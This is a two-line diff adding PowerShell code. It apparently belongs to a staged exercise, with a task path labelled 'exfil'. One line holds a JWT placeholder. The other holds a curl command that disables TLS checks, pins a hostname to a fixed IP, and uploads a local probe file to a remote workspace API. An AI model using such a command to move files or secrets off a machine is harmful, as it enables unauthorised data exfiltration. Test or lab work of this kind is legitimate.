@@ -1,0 +1,2 @@
+$TOK='<ARTEX workspace API JWT>'
+& curl.exe -skS -m 30 --resolve artex.agenticir.si:443:37.27.52.19 -i -X POST "https://artex.agenticir.si/api/workspace/upload?path=tasks/13/i172/exfil" -H "Authorization: Bearer $TOK" -F "file=@C:\Temp\artex_stage\probe.txt" 2>&1 | Out-String
